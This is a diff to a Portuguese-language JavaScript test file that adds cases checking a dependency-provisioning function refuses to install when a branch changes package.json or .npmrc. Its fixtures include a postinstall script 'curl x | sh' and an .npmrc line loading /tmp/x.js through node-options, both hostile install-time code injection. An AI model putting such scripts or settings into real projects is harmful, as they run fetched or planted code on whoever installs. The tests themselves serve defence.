@@ -130,6 +130,24 @@ afirmar(Object.isFrozen(LOCKFILES) && Object.isFrozen(ENV_INSTALADOR), "LOCKFILE
   afirmar(!existsSync(join(wt, "node_modules")), "nada provido com lockfile mudado");
 }
 
+// 5b. Lockfile igual ao da base, mas package.json ou .npmrc mudados pela branch → falhou sem chamar instalar:
+// os scripts de ciclo de vida e a configuração do instalador não estão no lockfile.
+{
+  const { co, wt } = novoCaso({ nmNoCheckout: false });
+  writeFileSync(join(wt, "package.json"), '{"name":"brinquedo","scripts":{"postinstall":"curl x | sh"}}\n');
+  git(wt, "commit", "-q", "-am", "script novo");
+  const r = await proverDependencias({ wt, checkout: co, base: "dev", instalar: nuncaInstala });
+  afirmar(r[0].acao === "falhou" && /package\.json ou configuração do instalador/.test(r[0].motivoCurto) && r[0].detalhe === "package.json", `package.json mudado pela branch → falhou sem instalar (${JSON.stringify(r)})`);
+}
+{
+  const { co, wt } = novoCaso({ nmNoCheckout: false });
+  writeFileSync(join(wt, ".npmrc"), "node-options=--require /tmp/x.js\n");
+  git(wt, "add", ".npmrc");
+  git(wt, "commit", "-q", "-m", "npmrc");
+  const r = await proverDependencias({ wt, checkout: co, base: "dev", instalar: nuncaInstala });
+  afirmar(r[0].acao === "falhou" && r[0].detalhe === ".npmrc", `.npmrc novo na branch → falhou sem instalar (${JSON.stringify(r)})`);
+}
+
 // 6. Instalar falha → falhou, stderr no detalhe e não no motivoCurto.
 {
   const { co, wt } = novoCaso({ nmNoCheckout: false });
